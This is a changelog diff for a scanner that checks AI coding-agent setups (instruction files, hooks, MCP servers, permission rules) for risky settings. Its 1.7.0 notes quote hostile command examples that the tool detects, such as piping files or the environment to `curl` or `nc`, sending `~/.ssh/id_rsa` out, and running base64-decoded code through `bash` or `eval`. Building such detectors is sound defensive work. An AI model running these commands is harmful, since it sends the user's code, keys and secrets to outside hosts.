@@ -1,5 +1,22 @@
 # Changelog
 
+## 1.7.0
+
+- The report is short. Each finding is one line with where it is, and the grade comes right below the list. `--explain` adds why each finding matters, its fix, its rule and the ID to accept its risk with, as well as what each file tells your agents.
+- On a computer with a history, the review comes after the findings. It names each file with a critical or high finding, so its settings aren't approved unread. A permission rule for a tool other than the shell is listed as a scoped rule; 1.6 called it a command.
+- New: an instruction file that has the agent pipe files, settings or history into a command that sends them, such as `tar czf - . | curl -T - https://…`, `env | curl --data-binary @- …` or `git diff | nc host 4444`. Sending to this computer isn't reported.
+- A secret file handed to `curl`, `wget`, `scp`, `rsync`, `tar`, `zip`, `base64` or `nc` in an instruction file, as in `curl -d @~/.ssh/id_rsa https://…`, is reported as a request to handle secret files. 1.6 missed it.
+- New: a hook, a hook script or an MCP server's command that runs code hidden in base64, such as `bash -c "$(echo … | base64 -d)"`, ``eval `… | base64 --decode` `` or inline Python or Node that decodes and runs it. It's critical. 1.6 reported a project's hook like this only as code that runs on its own, and missed it in your own settings. Decoding into a file isn't reported.
+- New: your own settings sending a model service's requests over plain `http://` to an address on the internet is high, since prompts, code and the API key cross it unencrypted. 1.6 only noted it. An address on a home or office network, a proxy and a telemetry collector are still only noted.
+- An MCP bridge such as `mcp-remote` given a plain `http://` address is reported like a server with a plain HTTP `url`.
+- A vendor's own installer in an instruction file, such as `curl -LsSf https://astral.sh/uv/install.sh | sh`, is a medium finding of its own. It was high, like any download piped into a shell, which failed `--fail-on high` for a project that only documents its setup. The installers are uv's, ruff's, rustup's, Bun's, Deno's, Docker's, Homebrew's, nvm's, pnpm's, fnm's, Poetry's, mise's, Claude Code's, Volta's and pyenv's, over https at the address their documentation gives. Anything else is still high, and so is a line with a second download on it.
+- The request for today's malware list names the command and nothing else. 1.6 and earlier also sent the CLI's version and the kind of system, and a `dnt` header with `DO_NOT_TRACK=1`. misconfig.ai no longer counts these requests.
+- The malware list in the release is from the week of the release, with 96 more listings from OSV.dev than 1.6 had. `.github/scripts/update-known.mjs` brings it up to date from the list misconfig.ai publishes, and a tag whose list is more than a week old isn't released.
+- `--fix` removes its backups from more than 30 days ago, apart from the ten newest runs. A backup is a whole settings file, with any secrets in it, and they were kept for good.
+- A second folder on the command line is refused. Before, it was checked in place of the first without a word.
+- `--help` lists the options by what they're for: checking, fixing, reviewing this computer, and output for scripts and CI.
+- The README starts with how to run the command, and the detail on reviewing this computer and on the JSON Lines keys is in `docs/review.md` and `docs/jsonl.md`.
+
 ## 1.6.0
 
 - `--fix` makes the fixes that can be made for you: it turns off Claude Code's bypass mode, takes out allow rules that let it run any command, sets Codex's `approval_policy` to `"on-request"`, turns off VS Code's tool auto-approval, and pins an MCP server's package to the version `npx` last installed on this computer, when it runs as `npx PACKAGE` with no version.
